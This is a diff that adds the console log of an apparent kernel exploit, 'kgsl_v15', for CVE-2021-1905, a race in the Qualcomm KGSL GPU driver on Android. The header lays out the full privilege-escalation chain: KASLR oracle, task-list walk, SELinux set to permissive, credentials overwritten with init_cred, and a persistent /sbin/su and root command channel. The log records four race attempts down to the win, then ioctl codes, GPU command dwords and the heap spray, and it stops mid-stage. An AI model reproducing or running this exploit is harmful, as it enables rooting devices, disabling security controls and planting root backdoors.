@@ -1,0 +1,869 @@
+== kgsl_v15 (V15) - CVE-2021-1905 KGSL SVM race + proof + AUTO slide + oracle + taskwalk/selinux/cred/disarm + usable-root + seccomp-clear + global /sbin/su ==
+   rev 1.0 (V15) | uid=10212 pid=7514 sizeof(void*)=8
+   trigger hints: XP=0xb0000000 XC=0xb0400000 PRE=0xb2000000 | ESIZE=0x200000 | magic=0xcafed00d
+   V4/V5: prefill=72 x2MiB  spray=512 x2MiB @0x50000000 (stride 0x200000) | attempts=10 timeout=3000 ms child-wait=3000 ms park-seconds=0
+   slide = AUTO (kimage_voffset variable via the proven PTE at V7); proof-tries=16
+   V4 GO = V3b trigger GO (gw32(Gorph) -> v1 magic) + [2] destroyed=1 + candidates>0.
+   V5 proof: candidates in page order (full sig only) -> p[9]:=p[0] (gw64 hi,lo) -> thrash/SETTLE -> mincore 512 regions vec[9]&1
+             -> owner region -> IMMEDIATELY p[9]:=0 restore.
+   V7 oracle: pa_zero=e8&PA_MASK -> kimage_voffset=(empty_zero_page+slide)-pa_zero -> map pa_of(_text), compare _text[0..15] with kernel.elf
+              -> read the kimage_voffset variable -> must equal computed.
+   V8 physvirt: memstart_addr (1GiB aligned) -> init_task readable -> tasks.next -> direct-map read -> _text linear alias.
+   V9 taskwalk: init_task.tasks (0x500) backwards; pid@0x5f8 comm@0x7c0 -> self -> mm(0x550)/pgd(0x40)/real_cred(0x7b0)/cred(0x7b8).
+   V10 selinux_enforcing<-0 ; V11 cred=real_cred=init_cred -> getuid()==0 ; V12 disarm all forged slots.
+   V13 usable-root (after V12 disarm): proof /data/local/tmp/kgsl_root_proof.txt (0600 root) + root command channel:
+       echo 'id' > /data/local/tmp/root_cmd ; sleep 1 ; cat /data/local/tmp/root_out  (log: kgsl_root_log.txt; no exit).
+   V9/V13 GO (0) / NO-GO (2) / NO-GO-ARMED (4) / NO-GO-PROOF (5) / NO-GO-ORACLE (6) / NO-GO-FINAL (7).
+
+[main] ===== attempt 1/10: fork fresh worker (new tgid -> fresh kgsl pagetable) =====
+
+========== worker pid=7517 ppid=7514 uid=10212 : attempt 1 ==========
+  [pre] [FREE] XP  (2 MiB @ 0xb0000000)
+  [pre] [FREE] XC  (2 MiB @ 0xb0400000)
+  [pre] [FREE] PRE (2 MiB @ 0xb2000000)
+  [pre] [FREE] SPRAY window 0x50000000..0x90000000 (512 x 2 MiB)
+[ OK ] open("/dev/kgsl-3d0") = fd 3 (worker tgid=7517)
+
+[ctx] DRAWCTXT_CREATE flags=0x12 (PREAMBLE|NO_GMEM_ALLOC)
+  [ioctl] DRAWCTXT_CREATE              cmd=0xc0080913 size=8 rc=0
+    -> drawctxt_id=3 flags=0x8052
+
+[pmem] GPUMEM_ALLOC_ID(cmd) size=0x10000
+  [ioctl] GPUMEM_ALLOC_ID(cmd)         cmd=0xc0300934 size=48 rc=0
+    -> id=1 flags=0xc0000 size=0x10000 mmapsize=0x10000 gpuaddr=0x0000000000300000
+    -> cmd CPU va=0x7d453a2000 gpuaddr=0x0000000000300000 mmapsize=0x10000
+
+[pmem] GPUMEM_ALLOC_ID(mark) size=0x1000
+  [ioctl] GPUMEM_ALLOC_ID(mark)        cmd=0xc0300934 size=48 rc=0
+    -> id=2 flags=0xc0000 size=0x1000 mmapsize=0x1000 gpuaddr=0x0000000000310000
+    -> mark CPU va=0x7d453a1000 gpuaddr=0x0000000000310000 mmapsize=0x1000
+
+[pmem] GPUMEM_ALLOC_ID(scratch) size=0x40000
+  [ioctl] GPUMEM_ALLOC_ID(scratch)     cmd=0xc0300934 size=48 rc=0
+    -> id=3 flags=0xc0000 size=0x40000 mmapsize=0x40000 gpuaddr=0x0000000000311000
+    -> scratch CPU va=0x7d45361000 gpuaddr=0x0000000000311000 mmapsize=0x40000 (need 139264 = 512 pages x 34 entries x 8)
+
+[E] GPUOBJ_ALLOC size=0x200000 flags=0x10000000 va_len=0x200000
+  [ioctl] GPUOBJ_ALLOC                 cmd=0xc0300945 size=48 rc=0
+    -> id=4 flags=0x100c0000 size=0x200000 mmapsize=0x200000
+  [info] pre            rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+
+[v1] svmmap(id=4, 0x200000, hint=NULL, fixed=0) -> 0x7ffe00000 errno=0 (Success)
+    v1 CPU VA = 0x00000007ffe00000
+    [PASS] inside the 64-bit SVM window [0x700000000, 0x800000000)
+[v1] CPU write/read smoke: wrote 0xa5a5a5a5 at v1[0], read 0xa5a5a5a5 -> OK
+  [info] after v1       rc=0 errno=0 (Success) gpuaddr=0x00000007ffe00000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x00000007ffe00000 id=4
+    [PASS] gpuaddr == va_addr == v1 VA (V2-style SVM mapping active)
+
+[mremap] mremap(v1=0x7ffe00000, old=0x200000, new=0x1000, flags=0) -> 0x7ffe00000 errno=0 (Success)
+    v1 is now a 4 KiB VMA at 0x7ffe00000 (E pages 1..511 are unmapped on the CPU side)
+  [info] after mremap   rc=0 errno=0 (Success) gpuaddr=0x00000007ffe00000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+    after mremap: gpuaddr=0x00000007ffe00000 va_addr=0x0000000000000000 -> va_addr==0: useraddr cleared by the tail VMA close -> PRE can pass get_mmap_entry
+
+[PRE] svmmap(id=4, 0x200000, hint=0xb2000000, MAP_FIXED) -> 0xffffffffffffffff errno=22 (Invalid argument)
+    [expected] -EINVAL from kgsl_mmu_map (KGSL_MEMDESC_MAPPED still set). The failure
+    path kgsl_mmu_put_gpuaddr->kgsl_mmu_unmap clears MAPPED; kgsl_mmu_unmap of the
+    never-mapped PRE range returns -ENODEV so PRE stays in the pagetable rbtree.
+  [info] after PRE      rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+    after PRE: gpuaddr=0x0000000000000000 va_addr=0x0000000000000000 -> gpuaddr=va_addr=0: MAPPED cleared, useraddr==0 -> both racing maps can pass get_mmap_entry
+
+[race] parent MAP_FIXED(XP=0xb0000000) -> 0xffffffffffffffff errno=22 (Invalid argument)  [FAIL]  (614 us)
+[race] child  MAP_FIXED(XC=0xb0400000) -> 0xb0400000 errno=0 (Success)  [SUCCESS]  (82 us)
+[race] waitpid: rc=0 (reaped) child status=0x0 (exited code=0)
+  [info] after race     rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+[race-check] xp_ok=0 xc_ok=1 info_ok(gpuaddr==XP||XC)=0
+[race-check] gpuaddr=0x0000000000000000 va_addr=0x0000000000000000 | parent: vp=0xffffffffffffffff errno=22 | child: vchild=0xb0400000 errno=0
+[no-go] RACE NOT WON on this attempt: GPUOBJ_INFO.gpuaddr=0x0000000000000000 is neither XP nor XC (va_addr=0x0000000000000000)
+    * parent MAP_FIXED(XP) failed: ret=0xffffffffffffffff errno=22 (Invalid argument)
+
+[cleanup] tear down attempt state (free E if live, unmap VMAs/spray, release ctx/PMEM, close fd)
+  [ioctl] DRAWCTXT_DESTROY             cmd=0x40040914 size=4 rc=0
+  [ioctl] GPUOBJ_FREE                  cmd=0x40200946 size=32 rc=0
+  [munmap] v1 0x7ffe00000 len=0x1000 rc=0 errno=0 (Success)
+  [check] GPUOBJ_INFO(id=4) after free+munmap: rc=-1 errno=22 (Invalid argument) -> id gone (expected -EINVAL)
+  [ioctl] GPUMEM_FREE_ID(scratch)      cmd=0xc0080935 size=8 rc=0
+  [munmap] scratch 0x7d45361000 len=0x40000 rc=0 errno=0 (Success)
+  [ioctl] GPUMEM_FREE_ID(cmd)          cmd=0xc0080935 size=8 rc=0
+  [munmap] cmd 0x7d453a2000 len=0x10000 rc=0 errno=0 (Success)
+  [ioctl] GPUMEM_FREE_ID(mark)         cmd=0xc0080935 size=8 rc=0
+  [munmap] mark 0x7d453a1000 len=0x1000 rc=0 errno=0 (Success)
+  [close] fd 3 rc=0 errno=0 (Success)
+[cleanup] clean (driver-pagetable teardown also drops any leaked rbtree entries)
+
+[worker] attempt 1: trigger race missed - retryable NO-GO (cleanup done)
+[main] attempt 1: trigger race missed (worker exit status=0x0). Starting a fresh worker...
+
+[main] ===== attempt 2/10: fork fresh worker (new tgid -> fresh kgsl pagetable) =====
+
+========== worker pid=7519 ppid=7514 uid=10212 : attempt 2 ==========
+  [pre] [FREE] XP  (2 MiB @ 0xb0000000)
+  [pre] [FREE] XC  (2 MiB @ 0xb0400000)
+  [pre] [FREE] PRE (2 MiB @ 0xb2000000)
+  [pre] [FREE] SPRAY window 0x50000000..0x90000000 (512 x 2 MiB)
+[ OK ] open("/dev/kgsl-3d0") = fd 3 (worker tgid=7519)
+
+[ctx] DRAWCTXT_CREATE flags=0x12 (PREAMBLE|NO_GMEM_ALLOC)
+  [ioctl] DRAWCTXT_CREATE              cmd=0xc0080913 size=8 rc=0
+    -> drawctxt_id=3 flags=0x8052
+
+[pmem] GPUMEM_ALLOC_ID(cmd) size=0x10000
+  [ioctl] GPUMEM_ALLOC_ID(cmd)         cmd=0xc0300934 size=48 rc=0
+    -> id=1 flags=0xc0000 size=0x10000 mmapsize=0x10000 gpuaddr=0x0000000000300000
+    -> cmd CPU va=0x7d453a2000 gpuaddr=0x0000000000300000 mmapsize=0x10000
+
+[pmem] GPUMEM_ALLOC_ID(mark) size=0x1000
+  [ioctl] GPUMEM_ALLOC_ID(mark)        cmd=0xc0300934 size=48 rc=0
+    -> id=2 flags=0xc0000 size=0x1000 mmapsize=0x1000 gpuaddr=0x0000000000310000
+    -> mark CPU va=0x7d453a1000 gpuaddr=0x0000000000310000 mmapsize=0x1000
+
+[pmem] GPUMEM_ALLOC_ID(scratch) size=0x40000
+  [ioctl] GPUMEM_ALLOC_ID(scratch)     cmd=0xc0300934 size=48 rc=0
+    -> id=3 flags=0xc0000 size=0x40000 mmapsize=0x40000 gpuaddr=0x0000000000311000
+    -> scratch CPU va=0x7d45361000 gpuaddr=0x0000000000311000 mmapsize=0x40000 (need 139264 = 512 pages x 34 entries x 8)
+
+[E] GPUOBJ_ALLOC size=0x200000 flags=0x10000000 va_len=0x200000
+  [ioctl] GPUOBJ_ALLOC                 cmd=0xc0300945 size=48 rc=0
+    -> id=4 flags=0x100c0000 size=0x200000 mmapsize=0x200000
+  [info] pre            rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+
+[v1] svmmap(id=4, 0x200000, hint=NULL, fixed=0) -> 0x7ffe00000 errno=0 (Success)
+    v1 CPU VA = 0x00000007ffe00000
+    [PASS] inside the 64-bit SVM window [0x700000000, 0x800000000)
+[v1] CPU write/read smoke: wrote 0xa5a5a5a5 at v1[0], read 0xa5a5a5a5 -> OK
+  [info] after v1       rc=0 errno=0 (Success) gpuaddr=0x00000007ffe00000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x00000007ffe00000 id=4
+    [PASS] gpuaddr == va_addr == v1 VA (V2-style SVM mapping active)
+
+[mremap] mremap(v1=0x7ffe00000, old=0x200000, new=0x1000, flags=0) -> 0x7ffe00000 errno=0 (Success)
+    v1 is now a 4 KiB VMA at 0x7ffe00000 (E pages 1..511 are unmapped on the CPU side)
+  [info] after mremap   rc=0 errno=0 (Success) gpuaddr=0x00000007ffe00000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+    after mremap: gpuaddr=0x00000007ffe00000 va_addr=0x0000000000000000 -> va_addr==0: useraddr cleared by the tail VMA close -> PRE can pass get_mmap_entry
+
+[PRE] svmmap(id=4, 0x200000, hint=0xb2000000, MAP_FIXED) -> 0xffffffffffffffff errno=22 (Invalid argument)
+    [expected] -EINVAL from kgsl_mmu_map (KGSL_MEMDESC_MAPPED still set). The failure
+    path kgsl_mmu_put_gpuaddr->kgsl_mmu_unmap clears MAPPED; kgsl_mmu_unmap of the
+    never-mapped PRE range returns -ENODEV so PRE stays in the pagetable rbtree.
+  [info] after PRE      rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+    after PRE: gpuaddr=0x0000000000000000 va_addr=0x0000000000000000 -> gpuaddr=va_addr=0: MAPPED cleared, useraddr==0 -> both racing maps can pass get_mmap_entry
+
+[race] parent MAP_FIXED(XP=0xb0000000) -> 0xffffffffffffffff errno=22 (Invalid argument)  [FAIL]  (600 us)
+[race] child  MAP_FIXED(XC=0xb0400000) -> 0xb0400000 errno=0 (Success)  [SUCCESS]  (85 us)
+[race] waitpid: rc=0 (reaped) child status=0x0 (exited code=0)
+  [info] after race     rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+[race-check] xp_ok=0 xc_ok=1 info_ok(gpuaddr==XP||XC)=0
+[race-check] gpuaddr=0x0000000000000000 va_addr=0x0000000000000000 | parent: vp=0xffffffffffffffff errno=22 | child: vchild=0xb0400000 errno=0
+[no-go] RACE NOT WON on this attempt: GPUOBJ_INFO.gpuaddr=0x0000000000000000 is neither XP nor XC (va_addr=0x0000000000000000)
+    * parent MAP_FIXED(XP) failed: ret=0xffffffffffffffff errno=22 (Invalid argument)
+
+[cleanup] tear down attempt state (free E if live, unmap VMAs/spray, release ctx/PMEM, close fd)
+  [ioctl] DRAWCTXT_DESTROY             cmd=0x40040914 size=4 rc=0
+  [ioctl] GPUOBJ_FREE                  cmd=0x40200946 size=32 rc=0
+  [munmap] v1 0x7ffe00000 len=0x1000 rc=0 errno=0 (Success)
+  [check] GPUOBJ_INFO(id=4) after free+munmap: rc=-1 errno=22 (Invalid argument) -> id gone (expected -EINVAL)
+  [ioctl] GPUMEM_FREE_ID(scratch)      cmd=0xc0080935 size=8 rc=0
+  [munmap] scratch 0x7d45361000 len=0x40000 rc=0 errno=0 (Success)
+  [ioctl] GPUMEM_FREE_ID(cmd)          cmd=0xc0080935 size=8 rc=0
+  [munmap] cmd 0x7d453a2000 len=0x10000 rc=0 errno=0 (Success)
+  [ioctl] GPUMEM_FREE_ID(mark)         cmd=0xc0080935 size=8 rc=0
+  [munmap] mark 0x7d453a1000 len=0x1000 rc=0 errno=0 (Success)
+  [close] fd 3 rc=0 errno=0 (Success)
+[cleanup] clean (driver-pagetable teardown also drops any leaked rbtree entries)
+
+[worker] attempt 2: trigger race missed - retryable NO-GO (cleanup done)
+[main] attempt 2: trigger race missed (worker exit status=0x0). Starting a fresh worker...
+
+[main] ===== attempt 3/10: fork fresh worker (new tgid -> fresh kgsl pagetable) =====
+
+========== worker pid=7521 ppid=7514 uid=10212 : attempt 3 ==========
+  [pre] [FREE] XP  (2 MiB @ 0xb0000000)
+  [pre] [FREE] XC  (2 MiB @ 0xb0400000)
+  [pre] [FREE] PRE (2 MiB @ 0xb2000000)
+  [pre] [FREE] SPRAY window 0x50000000..0x90000000 (512 x 2 MiB)
+[ OK ] open("/dev/kgsl-3d0") = fd 3 (worker tgid=7521)
+
+[ctx] DRAWCTXT_CREATE flags=0x12 (PREAMBLE|NO_GMEM_ALLOC)
+  [ioctl] DRAWCTXT_CREATE              cmd=0xc0080913 size=8 rc=0
+    -> drawctxt_id=3 flags=0x8052
+
+[pmem] GPUMEM_ALLOC_ID(cmd) size=0x10000
+  [ioctl] GPUMEM_ALLOC_ID(cmd)         cmd=0xc0300934 size=48 rc=0
+    -> id=1 flags=0xc0000 size=0x10000 mmapsize=0x10000 gpuaddr=0x0000000000300000
+    -> cmd CPU va=0x7d453a2000 gpuaddr=0x0000000000300000 mmapsize=0x10000
+
+[pmem] GPUMEM_ALLOC_ID(mark) size=0x1000
+  [ioctl] GPUMEM_ALLOC_ID(mark)        cmd=0xc0300934 size=48 rc=0
+    -> id=2 flags=0xc0000 size=0x1000 mmapsize=0x1000 gpuaddr=0x0000000000310000
+    -> mark CPU va=0x7d453a1000 gpuaddr=0x0000000000310000 mmapsize=0x1000
+
+[pmem] GPUMEM_ALLOC_ID(scratch) size=0x40000
+  [ioctl] GPUMEM_ALLOC_ID(scratch)     cmd=0xc0300934 size=48 rc=0
+    -> id=3 flags=0xc0000 size=0x40000 mmapsize=0x40000 gpuaddr=0x0000000000311000
+    -> scratch CPU va=0x7d45361000 gpuaddr=0x0000000000311000 mmapsize=0x40000 (need 139264 = 512 pages x 34 entries x 8)
+
+[E] GPUOBJ_ALLOC size=0x200000 flags=0x10000000 va_len=0x200000
+  [ioctl] GPUOBJ_ALLOC                 cmd=0xc0300945 size=48 rc=0
+    -> id=4 flags=0x100c0000 size=0x200000 mmapsize=0x200000
+  [info] pre            rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+
+[v1] svmmap(id=4, 0x200000, hint=NULL, fixed=0) -> 0x7ffe00000 errno=0 (Success)
+    v1 CPU VA = 0x00000007ffe00000
+    [PASS] inside the 64-bit SVM window [0x700000000, 0x800000000)
+[v1] CPU write/read smoke: wrote 0xa5a5a5a5 at v1[0], read 0xa5a5a5a5 -> OK
+  [info] after v1       rc=0 errno=0 (Success) gpuaddr=0x00000007ffe00000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x00000007ffe00000 id=4
+    [PASS] gpuaddr == va_addr == v1 VA (V2-style SVM mapping active)
+
+[mremap] mremap(v1=0x7ffe00000, old=0x200000, new=0x1000, flags=0) -> 0x7ffe00000 errno=0 (Success)
+    v1 is now a 4 KiB VMA at 0x7ffe00000 (E pages 1..511 are unmapped on the CPU side)
+  [info] after mremap   rc=0 errno=0 (Success) gpuaddr=0x00000007ffe00000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+    after mremap: gpuaddr=0x00000007ffe00000 va_addr=0x0000000000000000 -> va_addr==0: useraddr cleared by the tail VMA close -> PRE can pass get_mmap_entry
+
+[PRE] svmmap(id=4, 0x200000, hint=0xb2000000, MAP_FIXED) -> 0xffffffffffffffff errno=22 (Invalid argument)
+    [expected] -EINVAL from kgsl_mmu_map (KGSL_MEMDESC_MAPPED still set). The failure
+    path kgsl_mmu_put_gpuaddr->kgsl_mmu_unmap clears MAPPED; kgsl_mmu_unmap of the
+    never-mapped PRE range returns -ENODEV so PRE stays in the pagetable rbtree.
+  [info] after PRE      rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+    after PRE: gpuaddr=0x0000000000000000 va_addr=0x0000000000000000 -> gpuaddr=va_addr=0: MAPPED cleared, useraddr==0 -> both racing maps can pass get_mmap_entry
+
+[race] parent MAP_FIXED(XP=0xb0000000) -> 0xb0000000 errno=0 (Success)  [SUCCESS]  (87 us)
+[race] child  MAP_FIXED(XC=0xb0400000) -> 0xffffffffffffffff errno=16 (Device or resource busy)  [FAIL]  (104 us)
+[race] waitpid: rc=0 (reaped) child status=0x0 (exited code=0)
+  [info] after race     rc=0 errno=0 (Success) gpuaddr=0x00000000b0000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x00000000b0000000 id=4
+[race-check] xp_ok=1 xc_ok=0 info_ok(gpuaddr==XP||XC)=1
+[race-check] gpuaddr=0x00000000b0000000 va_addr=0x00000000b0000000 | parent: vp=0xb0000000 errno=0 | child: vchild=0xffffffffffffffff errno=16
+[no-go] V3b: only parent MAP_FIXED(XP) returned success and gpuaddr=0x00000000b0000000 EQUALS that successful mapping
+        -> consistent single mapping, no orphan candidate; cleanup/retry
+    * child  MAP_FIXED(XC) failed: vchild=0xffffffffffffffff errno=16 (Device or resource busy)
+
+[cleanup] tear down attempt state (free E if live, unmap VMAs/spray, release ctx/PMEM, close fd)
+  [ioctl] DRAWCTXT_DESTROY             cmd=0x40040914 size=4 rc=0
+  [ioctl] GPUOBJ_FREE                  cmd=0x40200946 size=32 rc=0
+  [munmap] v1 0x7ffe00000 len=0x1000 rc=0 errno=0 (Success)
+  [munmap] XP 0xb0000000 len=0x200000 rc=0 errno=0 (Success)
+  [check] GPUOBJ_INFO(id=4) after free+munmap: rc=-1 errno=22 (Invalid argument) -> id gone (expected -EINVAL)
+  [ioctl] GPUMEM_FREE_ID(scratch)      cmd=0xc0080935 size=8 rc=0
+  [munmap] scratch 0x7d45361000 len=0x40000 rc=0 errno=0 (Success)
+  [ioctl] GPUMEM_FREE_ID(cmd)          cmd=0xc0080935 size=8 rc=0
+  [munmap] cmd 0x7d453a2000 len=0x10000 rc=0 errno=0 (Success)
+  [ioctl] GPUMEM_FREE_ID(mark)         cmd=0xc0080935 size=8 rc=0
+  [munmap] mark 0x7d453a1000 len=0x1000 rc=0 errno=0 (Success)
+  [close] fd 3 rc=0 errno=0 (Success)
+[cleanup] clean (driver-pagetable teardown also drops any leaked rbtree entries)
+
+[worker] attempt 3: trigger race missed - retryable NO-GO (cleanup done)
+[main] attempt 3: trigger race missed (worker exit status=0x0). Starting a fresh worker...
+
+[main] ===== attempt 4/10: fork fresh worker (new tgid -> fresh kgsl pagetable) =====
+
+========== worker pid=7523 ppid=7514 uid=10212 : attempt 4 ==========
+  [pre] [FREE] XP  (2 MiB @ 0xb0000000)
+  [pre] [FREE] XC  (2 MiB @ 0xb0400000)
+  [pre] [FREE] PRE (2 MiB @ 0xb2000000)
+  [pre] [FREE] SPRAY window 0x50000000..0x90000000 (512 x 2 MiB)
+[ OK ] open("/dev/kgsl-3d0") = fd 3 (worker tgid=7523)
+
+[ctx] DRAWCTXT_CREATE flags=0x12 (PREAMBLE|NO_GMEM_ALLOC)
+  [ioctl] DRAWCTXT_CREATE              cmd=0xc0080913 size=8 rc=0
+    -> drawctxt_id=3 flags=0x8052
+
+[pmem] GPUMEM_ALLOC_ID(cmd) size=0x10000
+  [ioctl] GPUMEM_ALLOC_ID(cmd)         cmd=0xc0300934 size=48 rc=0
+    -> id=1 flags=0xc0000 size=0x10000 mmapsize=0x10000 gpuaddr=0x0000000000300000
+    -> cmd CPU va=0x7d453a2000 gpuaddr=0x0000000000300000 mmapsize=0x10000
+
+[pmem] GPUMEM_ALLOC_ID(mark) size=0x1000
+  [ioctl] GPUMEM_ALLOC_ID(mark)        cmd=0xc0300934 size=48 rc=0
+    -> id=2 flags=0xc0000 size=0x1000 mmapsize=0x1000 gpuaddr=0x0000000000310000
+    -> mark CPU va=0x7d453a1000 gpuaddr=0x0000000000310000 mmapsize=0x1000
+
+[pmem] GPUMEM_ALLOC_ID(scratch) size=0x40000
+  [ioctl] GPUMEM_ALLOC_ID(scratch)     cmd=0xc0300934 size=48 rc=0
+    -> id=3 flags=0xc0000 size=0x40000 mmapsize=0x40000 gpuaddr=0x0000000000311000
+    -> scratch CPU va=0x7d45361000 gpuaddr=0x0000000000311000 mmapsize=0x40000 (need 139264 = 512 pages x 34 entries x 8)
+
+[E] GPUOBJ_ALLOC size=0x200000 flags=0x10000000 va_len=0x200000
+  [ioctl] GPUOBJ_ALLOC                 cmd=0xc0300945 size=48 rc=0
+    -> id=4 flags=0x100c0000 size=0x200000 mmapsize=0x200000
+  [info] pre            rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+
+[v1] svmmap(id=4, 0x200000, hint=NULL, fixed=0) -> 0x7ffe00000 errno=0 (Success)
+    v1 CPU VA = 0x00000007ffe00000
+    [PASS] inside the 64-bit SVM window [0x700000000, 0x800000000)
+[v1] CPU write/read smoke: wrote 0xa5a5a5a5 at v1[0], read 0xa5a5a5a5 -> OK
+  [info] after v1       rc=0 errno=0 (Success) gpuaddr=0x00000007ffe00000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x00000007ffe00000 id=4
+    [PASS] gpuaddr == va_addr == v1 VA (V2-style SVM mapping active)
+
+[mremap] mremap(v1=0x7ffe00000, old=0x200000, new=0x1000, flags=0) -> 0x7ffe00000 errno=0 (Success)
+    v1 is now a 4 KiB VMA at 0x7ffe00000 (E pages 1..511 are unmapped on the CPU side)
+  [info] after mremap   rc=0 errno=0 (Success) gpuaddr=0x00000007ffe00000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+    after mremap: gpuaddr=0x00000007ffe00000 va_addr=0x0000000000000000 -> va_addr==0: useraddr cleared by the tail VMA close -> PRE can pass get_mmap_entry
+
+[PRE] svmmap(id=4, 0x200000, hint=0xb2000000, MAP_FIXED) -> 0xffffffffffffffff errno=22 (Invalid argument)
+    [expected] -EINVAL from kgsl_mmu_map (KGSL_MEMDESC_MAPPED still set). The failure
+    path kgsl_mmu_put_gpuaddr->kgsl_mmu_unmap clears MAPPED; kgsl_mmu_unmap of the
+    never-mapped PRE range returns -ENODEV so PRE stays in the pagetable rbtree.
+  [info] after PRE      rc=0 errno=0 (Success) gpuaddr=0x0000000000000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+    after PRE: gpuaddr=0x0000000000000000 va_addr=0x0000000000000000 -> gpuaddr=va_addr=0: MAPPED cleared, useraddr==0 -> both racing maps can pass get_mmap_entry
+
+[race] parent MAP_FIXED(XP=0xb0000000) -> 0xffffffffffffffff errno=16 (Device or resource busy)  [FAIL]  (99 us)
+[race] child  MAP_FIXED(XC=0xb0400000) -> 0xb0400000 errno=0 (Success)  [SUCCESS]  (54 us)
+[race] waitpid: rc=0 (reaped) child status=0x0 (exited code=0)
+  [info] after race     rc=0 errno=0 (Success) gpuaddr=0x00000000b0000000 flags=0x100c0000 size=0x200000 va_len=0x200000 va_addr=0x0000000000000000 id=4
+[race-check] xp_ok=0 xc_ok=1 info_ok(gpuaddr==XP||XC)=1
+[race-check] gpuaddr=0x00000000b0000000 va_addr=0x0000000000000000 | parent: vp=0xffffffffffffffff errno=16 | child: vchild=0xb0400000 errno=0
+[race] V3b RACE-HIT CANDIDATE: only child MAP_FIXED(XC) returned success, but GPUOBJ_INFO.gpuaddr=0x00000000b0000000
+       points at the *other* (failed) address -> memdesc state is inconsistent
+       (gpuaddr != the successful mapping's address; the failed call had already mapped it).
+       Following the original chain: probe Gorph with gw32.
+[race] RACE HIT: tracked(gpuaddr)=0x00000000b0000000 orphan(Gorph)=0x00000000b0400000 (xp_ok=0 xc_ok=1)
+        -> Gorph is the other one; gw32(Gorph, 0xcafed00d) must make v1[0] read the magic.
+[v1] pre-gw32: v1[0]=0xa5a5a5a5 (expected 0xa5a5a5a5 from the CPU smoke write)
+[gw32] CP_MEM_WRITE 0xcafed00d -> gpuaddr 0x00000000b0400000 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400000 00000000 cafed00d 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=1 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[v1] post-gw32: v1[0]=0xcafed00d -> MAGIC OK
+
+[attempt 4] TRIGGER GO: gpuaddr=0x00000000b0000000, Gorph=0x00000000b0400000, v1[0]=0xcafed00d (xp_ok=0 xc_ok=1).
+             V3b would park here; kgsl_v4 continues with the reclaim stage (same process).
+[aff] pinned to CPU0 (sched_getcpu=0) -> free + spray share one PCP list
+
+[prefill] 72 x GPUOBJ_ALLOC(2 MiB, USE_CPU_MAP) then GPUOBJ_FREE all
+          DT qcom,mempool-max-pages=32768 (4K pages); 72 x 512 = 36864 pages -> 4K pool full,
+          so E's 512 pages (freed next) fall to buddy/PCP instead of the KGSL pool
+[prefill] allocated=72 freed=72 -> 36864 pages offered to the KGSL 4K pool
+
+[free] GPUOBJ_FREE(E id=4) -> idr ref dropped; E still has v1 + XP VMA refs
+  [ioctl] GPUOBJ_FREE(E)               cmd=0x40200946 size=32 rc=0
+  [munmap] v1 0x7ffe00000 len=0x1000 rc=0 errno=0 (Success)
+  [munmap] XP 0xb0000000 len=0x200000 rc=0 errno=0 (Success)
+  [munmap] XC 0xb0400000 len=0x200000 rc=0 errno=0 (Success)
+[2] destroyed=1 (GPUOBJ_INFO(id=4) after GPUOBJ_FREE+munmap: rc=-1 errno=22 (Invalid argument); id gone (expected))
+
+[spray] 512 x 2 MiB MAP_PRIVATE|MAP_ANONYMOUS|MAP_FIXED at RBASE=0x50000000 (stride 0x200000), PROT_READ|PROT_WRITE (no mprotect)
+        per region: WRITE 22 qs[] 4K pages (u32 at page start), READ-ONLY page 8 (qn[4]) -> zero page/PTE_SPECIAL
+[3] sprayed 512 regions (requested 512)
+    (read-accumulator 0x00000000 keeps the index-8 read alive)
+
+[settle] thrash 8 MiB (evict/write-back CPU cache lines of the freshly written PTE pages)
+
+[tel] GPU CP_MEM_TO_MEM: 34 entries/page x 512 pages (qs[22]+qn[12]) via orphan Gorph=0x00000000b0400000
+      dst=scratch_gpu 0x0000000000311000 ; entry addr = Gorph + page*4096 + entry*8
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=2 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 0: pages   0.. 31 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=3 [tel, 10889 dwords]
